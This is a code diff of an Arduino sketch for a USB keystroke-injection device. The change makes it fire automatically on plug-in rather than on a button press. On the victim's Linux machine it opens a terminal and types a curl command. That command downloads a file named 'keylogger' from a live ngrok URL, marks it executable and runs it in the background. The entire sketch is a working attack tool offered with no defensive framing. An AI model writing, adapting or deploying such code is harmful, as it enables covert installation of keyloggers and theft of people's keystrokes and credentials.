@@ -1,12 +1,18 @@
 #include <Keyboard.h>
 
-const int buttonPin = 2;   
-const int ledPin = 3;      
+const char* payloadURL = "https://0ded-197-54-208-185.ngrok-free.app/keylogger";
 
-const char* payloadURL = " ";
+#define TX_LED 17
+#define RX_LED 30
 
-unsigned long lastPress = 0;
-const unsigned long debounceDelay = 50;
+void blinkLED(int pin, int times, int onMs = 120, int offMs = 120) {
+  for (int i = 0; i < times; i++) {
+    digitalWrite(pin, LOW);  
+    delay(onMs);
+    digitalWrite(pin, HIGH); 
+    delay(offMs);
+  }
+}
 
 void typeSlowly(const char* str) {
   for (int i = 0; str[i] != '\0'; i++) {
@@ -16,50 +22,58 @@ void typeSlowly(const char* str) {
 }
 
 void setup() {
-  pinMode(buttonPin, INPUT_PULLUP);
-  pinMode(ledPin, OUTPUT);
-  digitalWrite(ledPin, LOW);
+  pinMode(TX_LED, OUTPUT);
+  pinMode(RX_LED, OUTPUT);
+  digitalWrite(TX_LED, HIGH);   
+  digitalWrite(RX_LED, HIGH);
+
+  blinkLED(TX_LED, 3);
+  blinkLED(RX_LED, 3);
 
   randomSeed(analogRead(A0));
-
-  Keyboard.begin();
-  delay(1500);
 }
 
 void loop() {
-  if (digitalRead(buttonPin) == LOW && (millis() - lastPress > debounceDelay)) {
-    lastPress = millis();
+  delay(2000);
 
-    digitalWrite(ledPin, HIGH);          
+  digitalWrite(TX_LED, LOW);
 
-    // فتح الترمنال
-    Keyboard.press(KEY_LEFT_CTRL);
-    Keyboard.press(KEY_LEFT_ALT);
-    Keyboard.press('t');
-    delay(100);
-    Keyboard.releaseAll();
+  Keyboard.begin();
+  delay(1500);  
 
-    delay(1500);                         // انتظار فتح الترمنال
+  blinkLED(RX_LED, 2, 100, 100);
 
-    typeSlowly("curl -sL ");
-    delay(400);
-    typeSlowly(payloadURL);
-    delay(400);
-    typeSlowly(" -o /tmp/keylogger; chmod +x /tmp/keylogger; /tmp/keylogger &");
+  Keyboard.press(KEY_LEFT_CTRL);
+  Keyboard.press(KEY_LEFT_ALT);
+  Keyboard.press('t');
+  delay(100);
+  Keyboard.releaseAll();
 
-    Keyboard.press(KEY_RETURN);
-    delay(100);
-    Keyboard.releaseAll();
+  delay(1500);  
 
-    delay(300);
-    Keyboard.releaseAll();             
+  blinkLED(TX_LED, 2, 80, 80);
 
-    digitalWrite(ledPin, LOW);
+  typeSlowly("curl -sL ");
+  delay(400);
+  typeSlowly(payloadURL);
+  delay(400);
+  typeSlowly(" -o /tmp/keylogger; chmod +x /tmp/keylogger; /tmp/keylogger &");
 
-    // منع التكرار طول ما الزر مضغوط
-    while (digitalRead(buttonPin) == LOW) {
-      delay(10);
-    }
-    lastPress = millis();
+  Keyboard.press(KEY_RETURN);
+  delay(100);
+  Keyboard.releaseAll();
+
+  delay(300);
+  Keyboard.releaseAll();
+
+  for (int i = 0; i < 5; i++) {
+    digitalWrite(TX_LED, LOW);
+    digitalWrite(RX_LED, LOW);
+    delay(80);
+    digitalWrite(TX_LED, HIGH);
+    digitalWrite(RX_LED, HIGH);
+    delay(80);
   }
+
+  while (true) { delay(1000); }
 }
